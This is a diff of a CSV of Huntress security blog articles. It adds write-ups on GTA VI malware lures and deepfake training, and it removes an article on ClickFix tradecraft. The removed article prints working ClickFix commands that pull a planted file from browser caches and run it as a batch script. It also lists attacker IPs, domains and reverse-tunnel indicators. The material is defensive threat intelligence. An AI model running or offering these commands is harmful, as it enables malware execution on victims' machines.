@@ -1,5 +1,219 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text
-f24b2b605d6b,747ae08aa600,2026-12-09 21:00 UTC,Vulnerabilities & Patching,Huntress,Huntress Blog,Vulnerability Management; Threat Intelligence; Endpoint Security; Server & Workload Protection,Article,Exploitation of NemesIIS (CVE-2026-142748) Targets IIS Servers Running ASP.NET,https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet,"Background On December 8, Microsoft released fixes for a critical remote code execution vulnerability dubbed NemesIIS (CVE-2026-142748) impacting some websites running on the...","Acknowledgements: Special thanks to Mark O'Halloran, Olly Maxwell, Amelia Casley, Dray Agha, Harry Godridge, Jamie Dumas, Sam Proudfoot, Susannah Matt, Ethan Williams, Andrew Schwartz, and the entire Huntress SOC team for their contributions to this investigation and write-up.
+ebcb5311e8f5,ebcb5311e8f5,2026-12-10 14:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,Phishing Simulations; Threat Intelligence; AI Security; Email and Collaboration Security,Article,Deepfake Awareness Training | Managed SAT Episode Generator for Employees,https://www.huntress.com/blog/deepfake-awareness-training-episode-generator,"AI-generated deepfakes have become more accessible to threat actors, giving them a powerful tool to manipulate employees, steal credentials, enable fraud, or deliver malware","For many years, security awareness best practices advised end users to verify any suspicious requests out of band, whether in person, on the phone, or via video call. But when in-person isn't an option, what happens when you can no longer trust that the face or voice on the other end of the line is who they say they are? With AI deepfake threats on the rise, this question has become a reality.
+
+In November, the FBI seized the cloud infrastructure behind FaceStealer, a North Korean operation that stole more than $400 million in cryptocurrency over 18 months. Brett Leatherman, Operations Director of the FBI's Cyber Branch, said the attackers used deceptive social engineering to target people in the crypto and Web3 sectors. The delivery method was a video meeting, with targets joining what appeared to be a Zoom or Teams call featuring deepfake videos of people they thought they knew.
+
+Huntress has seen this playbook up close. In June 2025, an employee at a partner organization joined a group Zoom meeting that included deepfakes of their own senior leadership. When they ran into trouble with their microphone, the ""executives"" told them to download a Zoom extension to fix it. The extension was macOS malware. FaceStealer runs the same beat: a few seconds into the meeting, a mock audio error appears along with a link to fix it.
+
+AI-generated deepfakes have become more accessible to threat actors, giving them a powerful tool to manipulate employees, steal credentials, enable fraud, or deliver malware. And they work especially well when paired with other tactics: compromised accounts, convincing meeting invitations, a manufactured technical problem, and pressure to act quickly.
+
+With deepfakes leaving the realm of science fiction and showing up in real attacks, it's more important than ever that your end users are prepared to face them.
+
+Introducing the Deepfake Episode Generator
+
+With the Deepfake Episode Generator from Huntress Managed SAT, you can train your users to identify and defend against deepfake threats in a way that's sure to hit home. With just a single picture and a 30-second audio clip (and their consent, of course), you can build a custom training episode featuring an AI-generated version of a colleague your end users know and trust, such as the CEO. The episode will walk them through how deepfake attacks work, why they're convincing, and what employees can do to protect themselves and the business, all while giving them a firsthand look at just how realistic and convincing these attacks can be.
+
+With the individual's consent, an admin uploads a photo and a 30-second audio sample inside the Deepfake Episode Generator.
+
+You can generate the deepfake episode with just one photo, a 30-second voice recording, and the individual's consent.
+
+The Deepfake Episode Generator then creates a custom training episode for your organization, based on parameters set by Huntress. The episode includes a deepfake video of the trusted colleague that explains how and why threat actors can use deepfakes to target them.
+
+The deepfake included in the episode follows a preset script and gives a first-hand look at how convincing deepfakes can be
+
+Additionally, it includes slides with deeper information on the tradecraft and knowledge checks to ensure that it sticks. In the end, users will have a better understanding of how to identify deepfakes and what to do if they encounter one.
+
+Deepfake Episode Generator also includes slides with information on how to identify a threat and steps to take.
+
+Want to keep your people safe from deepfakes? Take Managed SAT for a spin with a free trial!
+
+Learn more about Huntress Managed SAT."
+d02a84441ff6,d02a84441ff6,2026-12-10 14:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,Endpoint Security; Threat Intelligence,Article,GTA VI Release Sparks a New Wave of Malware,https://www.huntress.com/blog/gta-vi-malware,"At the time, an actor known as ""Cyberleek"" had been leaking images, video, and an alleged early build of the game, and threat actors used that attention to push ISOs and other...","Background
+
+In September, we wrote about fake GTA VI downloads circulating before the game was released. At the time, an actor known as ""Cyberleek"" had been leaking images, video, and an alleged early build of the game, and threat actors used that attention to push ISOs and other malicious downloads stuffed with years-old commodity malware. We investigated these downloads and found that they were malicious scams.
+
+Fast forward to now: GTA VI officially launched on PlayStation and Xbox on November 19, 2026, but its developer (Rockstar Games) has yet to announce a PC release date. There's also a real leak now. According to press reports, an Xbox build of the game began circulating the day after launch, followed by its main executable a few days later, again released by “Cyberleek.” That kicked off community efforts to get the game running on Windows. One of these efforts, Project Leonida, drew a Discord community reported at nearly 180,000 members before video game developer Take-Two Interactive issued a DMCA notice that removed the project and roughly 3,000 forks from GitHub.
+
+For threat actors, this paved the way for a better lure than the one they had in September. A PC gamer searching for ""GTA 6 PC"" today will find news coverage saying that a port really is being developed, that it really was on GitHub, and that the original was taken down. That means a repository claiming to be a mirror, a fork, or an emulator build is believable in a way that a ""leaked ISO"" never was.
+
+We pulled apart these downloads. This post covers what they have in common, how they are distributed, and what victims should do if they run one. We have created three follow-up posts outlining the technical details for these downloads:
+
+Case 1: A fake emulator, a real copy of gVim, and an AutoIt loader
+
+Case 2: Two lures, one backdoor
+
+Case 3: REVSTEALER behind an MSI, Node.js, and a type-the-code gate
+
+Threat actors have always leveraged popular video games (or trending news) in order to distribute malware. Now, this is being accelerated by AI; generative AI tools help scammers make their GTA VI offers look more convincing and become easier to produce. The sheer volume of repositories we observed, paired with what we assess to be AI-generated lure content, suggests this tactic is scaling. We expect to continue to see more threat actors use these lures as a way to distribute malware.
+
+Distribution: Anywhere you could think to find it
+
+Downloads and files claiming to be GTA VI are everywhere: Some gamers are so excited to get their hands on it that they're actively vibe coding solutions to bring the game to PC before Rockstar officially releases it. Naturally, threat actors are using this to their advantage as much as they can, hopping in on the hype to distribute their malware for eager GTA VI consumers.
+
+Alleged GTA VI downloads can be found in many places. We found them on notorious piracy sites (Figure 1) or via simply conducting a Google search for “GTA VI PC Free Download” and clicking on the first link we found (Figure 2). We even saw the distribution of a GTA VI download through YouTube (Figure 3).
+
+Figure 1: GTA VI download on a famous piracy site
+
+Figure 2: GTA VI fake download containing an infostealer
+
+Figure 3: Distribution of a GTA VI download from YouTube
+
+However, almost all these examples above are confirmed fake and actually distribute malware. The fake downloads didn't stop there: we also found even more malware hosted on GitHub. We took these samples apart to look at exactly how they function. GitHub is an especially attractive target for threat actors, as many of the current attempts (sans malware) to bring the game to PC are also hosted there.
+
+GitHub is also a trusted domain, so threat actors can avoid using a sketchy-looking link. Attackers also boosted credibility by inflating star counts and polishing READMEs, making brand-new malicious repositories look like established, trustworthy projects. Even on GitHub, we found unique delivery methods and different malware. Some put the malicious archive directly in the repository's “Releases.” Others kept the repository clean and linked to an external download, such as Dropbox or a URL-shortening service, making it harder to flag.
+
+The repositories are being mass-produced. As seen in Figure 4, a single search returned page after page of repositories named GTA-6-Switch-Version--PC-Emulator-2026 under different accounts, each with the same description, the same topics, and a nearly identical star count. We also found other common names that were variations of gta6-pc-version and gta6-kytyps5.
+
+Figure 4: Identical fake GTA 6 repositories published under different GitHub accounts
+
+The lures also borrow credibility from real projects. Two of the downloads we analyzed presented themselves as builds of KytyPS5, a real open-source PlayStation 5 emulator, with one describing itself as ""a KytyPS5 stable build made for the best Grand Theft Auto VI experience on PC.""
+
+GitHub has been removing these quickly, and all four repositories behind the cases we investigated are already gone. However, new ones appear just as quickly. We also saw the operators adapt: one of the repositories we investigated avoided writing ""GTA 6"" anywhere in its text, relying instead on a gameplay screenshot in the README and the gta6-preload topic tag.
+
+Figure 5: The repository relied on a gameplay screenshot and the gta6-preload topic instead of naming the game
+
+Not every lure ends in a download. We also observed GTA VI lures using ClickFix, in which the ""installer"" is a web page with instructions. In one example, a page styled to look like a GitHub repository told the visitor to “temporarily pause” Microsoft Defender's real-time protection, open PowerShell, and paste a command to download and run a remote script.
+
+Figures 6 and 7: A GTA VI ClickFix lure asking the visitor to pause real-time protection and paste a command into PowerShell
+
+The three cases at a glance
+
+Case 1: A fake emulator, a real copy of gVim, and an AutoIt loader
+
+We found that the mass-produced GTA-6-Switch-Version--PC-Emulator-2026 repositories contain junk code in several programming languages and a README packed with search keywords. The README links to a Dropbox file that contains a password-protected archive, with the password provided in an accompanying text file.
+
+Inside is Setup.exe, a legitimately signed copy of gVim (the graphical version of the Vim text editor), next to a malicious vim64.dll. When the victim runs the legitimate program, it loads the malicious library (via a technique known as DLL sideloading). That starts an AutoIt loader, which:
+
+Repeatedly prompts for administrator rights until the victim accepts.
+
+Checks for sandboxes and patches the Windows components that security tools rely on for script inspection and telemetry collection (AMSI and ETW).
+
+Creates two scheduled tasks so it survives a reboot.
+
+Shows a fake ""Application Error"" so the victim believes the install simply failed.
+
+Behind that error message, the malware injects an infostealer into process memory for explorer.exe. It collects browser passwords and session cookies, Steam and Roblox sessions, and a profile of the machine, then checks in with its command-and-control (C2) server every 5 minutes for further instructions, which may include downloading and running additional programs.
+
+Read the full Case 1 analysis
+
+Case 2: Two lures, one backdoor
+
+We also found two repositories with different pitches, which turned out to be the same operation. One offered gta-stable-win64.zip as a KytyPS5 emulator build. The other offered PASS.2026.zip as a full GTA 6 PC installer, in a password-protected archive that keeps scanners from inspecting its contents.
+
+The executables inside are the same Rust-built crypter, a program that hides another program from security tools. Their code differs by 3 bytes out of 207,360; they were built nine minutes apart on November 23, and the backdoors they carry call the same C2 server.
+
+What stands out in this case is the order of operations. Before it releases its payload, the crypter raises a User Account Control (UAC) prompt that names Windows PowerShell, with Microsoft as the verified publisher. If the victim approves it, a hidden script disables Microsoft Defender's cloud reporting and sample submission and excludes several folders from scanning. Only then is the backdoor written to disk and started.
+
+The backdoor installs itself as RuntimeBroker.exe, creates four scheduled tasks, and waits for the operator to send it modules to run. In this case, we did not retrieve a module, so we did not observe what victims of these lures ultimately receive. A public write-up of an earlier infection involving what appears to be the same backdoor reported an information stealer being delivered, and it is reasonable to expect the same here.
+
+Read the full Case 2 analysis
+
+Case 3: REVSTEALER behind an MSI, Node.js, and a type-the-code gate
+
+The repository in this third case never mentions GTA VI by name and links out to InstaIler_by_DevLabs.zip (note the capital ""I"" standing in for the lowercase ""l"" in ""Installer""). The archive is 104 MB, about 90 MB of which is random filler that nothing ever reads. The one file that matters is an MSI that does not install a game. It registers itself on the system as an application called ""PDF.""
+
+The MSI installs a genuine, signed copy of Node.js and uses it to decrypt and load the payload in stages. The result is an infostealer that runs inside a legitimately signed process and is never written to disk in the clear.
+
+The payload matches REVSTEALER, an infostealer documented by Elastic Security Labs in September that was previously spread through fake game cheats and mod menus. Before it does anything else, it displays a small window containing a random six-character code and waits for the user to enter it, which is a built-in block against automated sandboxes.
+
+Once past that check, REVSTEALER goes after browser logins and cookies, crypto wallets, password manager files, messenger and gaming sessions, VPN and remote access clients, and documents. It can also download and run further files, so the infection may not end with the theft.
+
+Read the full Case 3 analysis
+
+One lure, three toolchains
+
+Put side by side, the three cases share a pattern. We found no code or infrastructure linking them to each other.
+
+Case 1
+
+Case 2
+
+Case 3
+
+Lure
+
+""PC emulator"" repository linking to a Dropbox download
+
+KytyPS5 ""emulator build""; password-protected ""PC installer""
+
+""PC installer"" linked from a repository
+
+First stage
+
+AutoIt loader, DLL side-loaded through legitimate gVim
+
+Rust crypter, padded to 11.4 MB
+
+MSI in a 104 MB padded archive
+
+Scanner evasion
+
+Password-protected archive, AMSI and ETW patching
+
+Padding, password-protected archive, Defender exclusions
+
+Padding, signed Node.js host, in-memory payload
+
+Sandbox evasion
+
+Sandbox, VM, and honeypot checks
+
+VM, GPU, and debugger checks
+
+Type-the-code window, VM checks
+
+Payload
+
+Unattributed infostealer that can also run commands
+
+Modular backdoor; module not observed
+
+REVSTEALER infostealer and loader
+
+C2
+
+Port 3093, with fallback domains and an Ethereum smart contract as a final fallback
+
+WebSocket on TCP/406, DuckDNS fallbacks
+
+HTTPS; address published via Polygon and Telegraph
+
+None of these cases depend on novel malware. What makes them effective is timing and packaging: a believable story, a trusted hosting platform, and delivery chains built specifically so that automated scanning sees nothing wrong.
+
+A few techniques show up in more than one case:
+
+Legitimate, signed programs do the work. gVim, AutoIt, Node.js, and PowerShell are all genuine. The malicious part is the library, script, or command they are handed.
+
+Padding and passwords aim to keep scanners out. Archives are inflated with filler to exceed scanning size limits, or encrypted with a password that is handed to the victim in a README or a folder name.
+
+The victim is asked to help. Approving an administrator prompt, typing a confirmation code, or pausing antivirus are all steps a person will take for a game they want, and steps an automated analysis system will not.
+
+The C2 is built to survive takedowns. All three cases have fallback ways to find their server, and two of them store a backup address on a public blockchain.
+
+Mitigation Guidance
+
+For gamers. There is no official PC version of GTA 6, and Rockstar has not announced a date. Anything offering one today is at best an unauthorized build of leaked code and, far more often, malware. A few specific warning signs from the samples above:
+
+A ""game"" or ""emulator"" download of a few megabytes, or a large archive that is mostly filler.
+
+A password-protected archive with the password in the folder name or README.
+
+An installer that asks for administrator rights, asks you to turn off antivirus protection or add an antivirus exclusion, or asks you to paste a command into PowerShell or the Run dialog.
+
+A window asking you to type a code to ""confirm"" before anything installs.
+
+Stars and forks are not evidence. The repositories we saw were published in bulk with matching star counts.
+
+A legitimate-looking program can load a malicious library packaged beside it.
+
+If you ran one of these: Disconnect the machine from the network. From a different, clean device, change your passwords, sign out of all active sessions for email, Discord, Steam, and banking, and turn on multi-factor authentication (MFA). Move any cryptocurrency held in wallets on that machine. Then reimage the system.
+
+Conclusion
+
+With the recent release of GTA VI (coupled with a real leak and subsequent community projects), these types of malicious fakes are even more convincing. At the same time, the volume of repositories and what we assess as AI-generated lure content suggest generative AI may be helping threat actors make these offers easier to produce at scale. We expect this to continue until an official PC release and probably beyond, as mods, trainers, and DLC give threat actors new targets to imitate.
+
+The malware will keep changing. The three cases we highlighted didn’t share any code or infrastructure, and new repos pop up as quickly as the old ones get pulled. What doesn't change is what the attackers want victims to do: grab something from an unofficial source, click through the prompt, ignore the warning. Saying no to that is still the best defense we've got."
+f24b2b605d6b,747ae08aa600,2026-12-10 04:00 UTC,Vulnerabilities & Patching,Huntress,Huntress Blog,Vulnerability Management; Threat Intelligence; Endpoint Security; Server & Workload Protection,Article,Exploitation of NemesIIS (CVE-2026-142748) Targets IIS Servers Running ASP.NET,https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet,"Background On December 8, Microsoft released fixes for a critical remote code execution vulnerability dubbed NemesIIS (CVE-2026-142748) impacting some websites running on the...","Acknowledgements: Special thanks to Mark O'Halloran, Olly Maxwell, Amelia Casley, Dray Agha, Harry Godridge, Jamie Dumas, Sam Proudfoot, Susannah Matt, Ethan Williams, Andrew Schwartz, and the entire Huntress SOC team for their contributions to this investigation and write-up.
 
 Background
 
@@ -4536,326 +4750,3 @@ send,
 sc-observation-lab
 
 Machine names excluded as a target when the worm pushes its payload to every session on a panel, likely to prevent the attacker from infecting their own devices"
-eaeee1f4004d,eaeee1f4004d,2026-11-10 14:00 UTC,General Security News,Huntress,Huntress Blog,Threat Intelligence; Endpoint Security,Article,Beyond the clipboard: The evolving tradecraft of ClickFix,https://www.huntress.com/blog/the-evolving-tradecraft-of-clickfix,"The pages are often hosted on attacker-controlled infrastructure, but we have also seen threat actors leverage cloud-based services to circumvent detection","Acknowledgments: Special thanks to Nick Roddy and Lindsey Welch for their contributions to this investigation and writeup.
-
-Background
-
-Threat actors love ClickFix, a tactic most commonly known for tricking users into executing commands that download malicious scripts, loaders, or infostealers. Although this social engineering trick has been around for a while, threat actors continue to find new ways to utilize it. Just since early August, we've published blogs about the following:
-
-A ClickFix campaign that mimics Amazon and calls the finger utility
-
-Custom GPTs funneling targets to ClickFix lures
-
-A ClickFix-style prompt to ""decrypt"" a Google Doc
-
-A macOS-focused campaign using a ClickFix lure to determine what payload to deliver
-
-This is just a taste of the ClickFix tradecraft we've seen in recent months. For instance, we've recently been seeing it used as an initial access step leading to lateral movement. We've also seen it use browser-cache-seeded delivery chains, deliver remote access trojans (RAT) that utilize node.js, and even reconstruct executable payloads from data hidden in image files. Not only that, but we continue to track interesting trends in the way ClickFix has been initially delivered.
-
-This isn't the first time we've taken a broader look at ClickFix tradecraft, and it probably won't be the last. Consider this a snapshot of what we're currently seeing ""beyond the clipboard,"" so to speak.
-
-Delivery through malvertising
-
-Several recent ClickFix campaigns leverage malvertising, attempting to lure their targets to malicious landing pages. This may not be new, but it is nevertheless important to stay vigilant. The pages are often hosted on attacker-controlled infrastructure, but we have also seen threat actors leverage cloud-based services to circumvent detection.
-
-Typosquatting
-
-One recent incident started when a user performed a Bing search for ""Westlaw,"" a popular legal research service for lawyers, and clicked on a paid ad in the results. While the page is no longer active, logs show that the link redirected to a typosquatted domain https://vvestalw.ghost[.]io and a page titled ""Westlaw - Legal Research Platforms | Thomson Reuters."" After a couple of redirects (included in the IOCs section below) the user was brought to a fake site at https[:]//westlaw-signon[.]com, designed to look like the real site on the Thomson Reuters domain, and presented a standard ClickFix workflow.
-
-SEO poisoning
-
-Another campaign that we have seen attempts to trick users searching for LinkedIn, or alternatively real estate, to visit the threat actor's site instead.
-
-Figure 1: Sponsored search ad leading to a spoofed LinkedIn site.
-
-Upon visiting the site, the user is presented with what looks like a Cloudflare ""Verify that you are human"" turnstile. Checking the checkbox initiates the ClickFix process.
-
-Figure 2: Fake ""Verify that you are human"" turnstile.
-
-Compromised websites
-
-In other campaigns the initial presentation is even more polished, as is the case with this example of a dental practice website that was temporarily compromised with ClickFix, discovered by Huntress security researcher John Hammond.
-
-Figure 3: Compromised dental site with Manage Consent controls that launches a fake verification.
-
-The page included your typical Manage Consent pop-up, which was actually used as part of the lure. If the user clicked Accept—or clicked anywhere for that matter—they were presented with a fake Cloudflare ""Verify that you are human"" turnstile.
-
-Figure 4: Another example of a fake ""Verify you are human"" turnstile.
-
-PowerShell-based fake verifications
-
-If a user checks the box in any of these fake ""verify that you are human"" turnstiles, ClickFix instructions are presented, similar to the following.
-
-Figure 5: ClickFix instructions.
-
-A PowerShell command is put into the clipboard at this point, containing malicious instructions. However, we've recently noticed attackers including some form of output that the user will see that makes it appear as though a verification process is taking place. These fake verification messages likely reassure the target that the command they just pasted is doing what the page promised, drawing further attention away from the malicious activity by presenting what appears to be part of a legitimate security check.
-
-For example, some ClickFix campaigns open a terminal and display messages, with colored text, that make it appear as though a verification process is underway. However, what's actually happening is the payload is being downloaded and executed.
-
-Figure 6: Examples of fake verification messages displayed in the terminal.
-
-Some PowerShell even includes alternate messages. For instance, if a check for the presence of the payload at the end of the command fails, it displays an error. This may be designed to convince the user to try downloading it again, if for whatever reason the command didn't work.
-
-Figure 7: PowerShell command showing the message displayed if the download check fails.
-
-A message in a terminal is one thing, but some ClickFix commands go far further. In the case of the compromised dental site above, the copied PowerShell included an elaborate script to create a window that presented a detailed series of ""checks,"" along with animated progress bars that turned green when complete.
-
-Figure 8: Fake Cloudflare Security Challenge built entirely from pasted PowerShell ClickFix command.
-
-Payloads
-
-ClickFix is still most often associated with a simple outcome: a user executes a command that downloads a script, loader, or infostealer. But recent incidents have shown that the technique can lead to much more varied payloads.
-
-That variety shows up in two areas—what ClickFix delivers and what attackers do with the foothold it creates. The technique can deliver different types of malware, help attackers establish persistence and expand access across an environment, or serve as the first stage in a more complex delivery chain.
-
-Not an RMM? RATs
-
-While ClickFix attacks often deliver infostealers and loaders, Huntress has occasionally observed remote access trojans (RATs) delivered as the final payload. For instance, one of the campaigns mentioned above abused ChatGPT's Custom GPT feature to trick users into downloading a Windows MSI installer that drops a custom RAT.
-
-In another ClickFix campaign that relied on an MSI installer, the final payload masqueraded as a remote monitoring and management (RMM) tool dubbed DuskDesk—a possible nod to RustDesk, an open source RMM. However, DuskDesk is actually a Node.js-based RAT.
-
-In two incidents investigated by Huntress, an MSI package from apirequestaccess[.]com installed a Node.js wrapper into the user's AppData directory to launch malicious JavaScript (LimeMint.js).
-
-Along with spawning PowerShell for system fingerprinting, the malware established persistence by creating a user Run key named ""DuskDesk"" that executes node.exe with launch.js at every user logon.
-
-While DuskDesk might be mistaken for a legitimate RMM in the user's environment, active connections revealed that node.exe established a TCP connection to the remote IP address 167.148.201[.]104 on port 3861, potentially enabling the attacker to establish command-and-control (C2) capability.
-
-While similar tradecraft has been reported elsewhere, the incidents we investigated feature evolved tradecraft, including a more configurable DAT file and the addition of wrapped PowerShell commands.
-
-Lateral movement to the domain controller
-
-We've seen instances of lateral movement where threat actors used ClickFix to deliver a loader that pulled down a RAT, enabling them to jump to another system. These threat actors established a foothold, eventually using built-in tools to move laterally.
-
-In one incident back in February, a ClickFix prompt led to the installation of the Matanbuchus 3.0 loader and then AstarionRAT. The operator used this RAT to perform reconnaissance, steal credentials, and eventually use PsExec to hop to a Windows Server and two domain controllers.
-
-In a separate incident in May, a ClickFix attack against an unmonitored endpoint led to the installation of the Potemkin loader, RMMProject, and EtherRAT. SMBExec was used to deploy the malware through administrative shares, compromising 11 hosts before it was stopped.
-
-Unlike these two examples, an incident in early September did not rely on a dedicated RAT as its primary foothold. Instead, the threat actor leveraged a lightweight execution and persistence chain using native Windows administration protocols to move from an initial endpoint to the domain controller and then create a reverse SSH tunnel.
-
-The ClickFix command in this incident downloaded a ZIP file named cf_verify.zip into the user's Temp folder, created a folder named C:\ProgramData\f8f33b09aed97a47, and extracted the contents of the ZIP file to it, which created the following files:
-
-1.bat
-
-CertEnrollCtrl.exe
-
-CertEnroll.dll (a malicious DLL used for DLL sideloading)
-
-It then executed 1.bat, which created a user Run key and a scheduled task (both named CertEnrollCtrl_Y0db6oZq9) to run CertEnrollCtrl.exe. This executable uses the Windows Command Shell to launch a PowerShell script that performs Active Directory reconnaissance using multiple native Windows utilities:
-
-nltest.exe to enumerate domain trust relationships and identify domain controllers
-
-net.exe to query Domain Admins group membership and user account details
-
-whoami.exe to identify the current user context
-
-findstr.exe to filter command output for OS and network-configuration details
-
-Several more files were added to the Temp folder, including a TXT file (%LocalAppData%\Temp\6341434163416441.txt) that contained a Base64-encoded PowerShell command that does the following:
-
-Defines a working folder C:\ProgramData\ShService and drops an SSH private key into it
-
-Sets up a reverse SSH tunnel and connects to attacker-controlled infrastructure located at 23.227.199[.]41
-
-Creates a scheduled task named SysyService
-
-Next, the attacker used WinRM to laterally move to the primary domain controller. Once access was obtained, the attacker created a new user account and attempted to add it to the local administrators group. They then created a second reverse SSH tunnel using the same PowerShell script described above.
-
-Steganographic delivery chains
-
-In another interesting incident, we observed a ClickFix steganographic delivery chain in which a user-executed command initiated a multi-stage attack that reconstructed executable payloads from data that was hidden inside PNG files.
-
-This isn't the first time we've seen ClickFix leverage steganographic techniques, though there are some differences this time. The threat actors in the earlier incident hid shellcode instructions within images; this time it's full-blown executables.
-
-The PowerShell copied via ClickFix triggered a fake Cloudflare verification inside a terminal window, similar to what has been described above. While displaying the fake verification, the PowerShell script dropped a compressed archive named verify_pkg.zip into the victim's C:\Users\user\AppData\Local\Temp\ folder. The command then unpacked this archive and placed a legitimate, signed Microsoft binary (LockScreenContentServer.exe) into C:\ProgramData\7168f7f870a45fbb\. Accompanying this trusted executable was a rogue DLL and a batch file named 1.bat.
-
-The 1.bat file was then launched through cmd.exe, and served as a multi-stage PowerShell stager. To evade traditional network monitoring and file-based security controls, this stager relied on steganography. It retrieved benign-looking PNG image files that secretly contained embedded executable binaries within their pixel data. The PowerShell script extracted these hidden payloads, reconstructed the malicious binaries on disk, and executed them.
-
-With the payload successfully reconstructed, the malware established persistent background execution by creating a scheduled task, as well as a Run key in the registry. These steps provided the threat actor with remote access to further their attack.
-
-Cache me if you can
-
-A recent investigation conducted by John Hammond uncovered an attack that varied its actions based on the browser in use in order to carry out a browser-cache-seeded delivery chain designed to deliver a whole trove of malware.
-
-This is actually the compromised dental site mentioned previously, but to quickly recap, if a user clicked on the Manage Consent dialog box, a ""Verify you are human"" turnstile appeared. This led to a ClickFix attack that created a window with progress bars displaying fake network checks.
-
-Figure 9: Compromised dental site previously discussed.
-
-Early on, a check takes place to determine what browser the target is using. This check ultimately determines the ClickFix command that is served up to the user. For example:
-
-Firefox:cmd /c for /r ""%LOCALAPPDATA%\Mozilla\Firefox\Profiles"" %f in (f_*) do @if %~zif==17635 copy ""%f"" %TEMP%\t.bat >nul 2>nul&%TEMP%\t.bat
-
-Chrome:cmd /c for /r ""%LOCALAPPDATA%\Google\Chrome\User Data"" %f in (f_*) do @if %~zif==17635 copy ""%f"" %TEMP%\t.bat >nul 2>nul&%TEMP%\t.bat
-
-Brave:cmd /c for /r ""%LOCALAPPDATA%\BraveSoftware\Brave-Browser\User Data"" %f in (f_*) do @if %~zif==17635 copy ""%f"" %TEMP%\t.bat >nul 2>nul&%TEMP%\t.bat
-
-The only difference between these commands is the folder location it points to for each browser's cache. Regardless of the browser, each command iterates through the files in the cache, looking for one that is 17,635 bytes in size.
-
-It turns out that when the fake dental side was initially loaded, a 17,635-byte file was included and saved into the cache. When the ClickFix command finds this file, it copies it to the Temp folder as a batch file and executes it. This results in several stage two payloads, with one PowerShell file in turn calling several more malicious payloads.
-
-Combating ClickFix
-
-As we said at the beginning, attackers love ClickFix. Its prevalence as an attack technique leaves little doubt of this, and the fact that threat actors continue to come up with new and novel ways to utilize it only drives the point home.
-
-It doesn't appear that these newer uses for ClickFix are part of one group's attempt to further the technique. Rather, unconnected threat actors or groups have observed how successful ClickFix has been in tricking targets and are experimenting with new ways to leverage it.
-
-Fortunately, there are several things that can be done to combat ClickFix attacks.
-
-Stop the paste
-
-At its core, ClickFix is a social engineering attack mechanism, designed to take advantage of less technical or informed users. Combatting this requires user training to recognize ClickFix lures.
-
-Train users to never paste commands into a Run dialog box, a terminal, PowerShell, or anything else at a web page's request. Emphasize that legitimate CAPTCHAs or ""verification"" workflows never require you to execute shell commands. Finally, encourage users to report suspicious pages to their Security or IT departments.
-
-Control what can execute
-
-In parallel, it's important to harden script and application execution on the endpoint. Utilize application control tools or allowlisting for untrusted executables. Block the execution from user-writable locations like the Temp folder and implement controls for unsigned binaries and suspicious archive extraction. Finally, limit the access to local administrator privileges, as well as opening the Run dialog box or a command prompt.
-
-Detect the chain
-
-Even with user training and endpoint controls in place, organizations should monitor for the behaviors that follow a successful ClickFix execution:
-
-A browser or user-launched process spawning cmd.exe, PowerShell, or Windows Terminal
-
-Encoded PowerShell commands
-
-Execution-policy bypasses
-
-Archives or executables appearing in user-writable locations
-
-Detection should also extend beyond initial execution. New scheduled tasks, new Run keys, or unexpected SSH connections can all indicate that something is amiss. Because payloads and file names can change, defenders should focus on the sequence of activity rather than relying solely on hashes, domains, or other static indicators.
-
-Indicators of Compromise (IOCs)
-
-Lateral movement attack
-
-Item
-
-Description
-
-https://vvestalw.ghost[.]io/
-
-Typosquatted redirector presented after the Bing search.
-
-https://moziw[.]com/vvestalw/
-
-Additional redirector in the delivery chain.
-
-https://westlaw-signon[.]com/
-
-ClickFix landing page that displayed the fake verification workflow.
-
-cf_verify.zip
-
-Staged malicious ZIP written to the user's temporary directory.
-
-C:\ProgramData\f8f33b09aed97a47\
-
-Staging directory containing the extracted payload files.
-
-1.bat
-
-Staged batch script that established the Run key and scheduled-task persistence.
-
-CertEnrollCtrl.exe
-
-Executable abused as a DLL-sideloading host for CertEnroll.dll.
-
-CertEnroll.dll
-
-Malicious DLL extracted from the staged archive.
-
-6341434163416441.txt
-
-Temporary file containing a Base64-encoded PowerShell command.
-
-C:\ProgramData\ShService\r.ps1
-
-PowerShell script used to establish the reverse SSH tunnel.
-
-23.227.199[.]41
-
-Attacker-controlled remote host used for reverse SSH tunneling.
-
-CertEnrollCtrl_Y0db6oZq9
-
-The name of the scheduled task and Run key value created by 1.bat for persistence.
-
-SysyService
-
-Scheduled task created to maintain the reverse tunnel.
-
-Stenographic attack
-
-Item
-
-Description
-
-LockScreenContentServer.exe
-
-SHA256: de9d325af3156232c34916840210efb5706d6e6a5eba1827c8240e4f71c09fa2
-
-Legitimate, signed Microsoft binary dropped in C:\ProgramData\7168f7f870a45fbb\ and used as the trusted executable in the DLL-sideloading chain.
-
-dui70.dll
-
-SHA256: ed37c12fc4beea98722f6f308cec45e6440c3089e1a002c837bed147fbeb0c52
-
-Malicious DLL paired with LockScreenContentServer.exe for DLL sideloading.
-
-1.bat
-
-SHA256: 4155a4c7e857d9b613e14cf00e148037859cf627cf4004f5a4257f2cd29de2cb
-
-Malicious batch file launched through cmd.exe and used as a multi-stage PowerShell stager.
-
-LockScreenContentServer_qQrRrJiHX
-
-Scheduled-task name and user Run key value used for persistence.
-
-HKU\S-1-12-1-2467919044-1094609404-2049208971-2597337003\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
-
-Registry path used for user Run key persistence.
-
-DuskDesk RAT attack
-
-Item
-
-Description
-
-apirequestaccess[.]com
-
-Attacker-controlled domain used to deliver the MSI package. Its api prefix resembles domains seen in related Node.js malware cases.
-
-http://apirequestaccess[.]com/cfirm.php?token=QsKjQ1pEd43R33hJ1xV4LQwIVE8
-
-Malicious MSI download URL. The token is case-specific and should be retained in the underlying case record, but the normalized domain and path are more useful as publication-facing indicators.
-
-151.240.151[.]76
-
-IP address associated with apirequestaccess[.]com.
-
-Node.exe
-
-SHA256: e921fe5307e29bf6fd00000dd594356affd3a7b044e52720c7f10decbdc305b9
-
-Malicious Node.js runtime executable installed with the RAT.
-
-LimeMint.js
-
-Malicious JavaScript implant launched by the Node.js runtime.
-
-launch.js
-
-Node.js launcher used to start the DuskDesk execution chain.
-
-UmberOceanTan.dat
-
-Configurable data file containing the RAT's operational configuration.
-
-DuskDesk
-
-User Run key value used to launch node.exe with launch.js at user logon.
-
-167.148.201[.]104:3861
-
-Remote TCP destination observed for node.exe. The source narrative identifies this as a potential command-and-control endpoint."
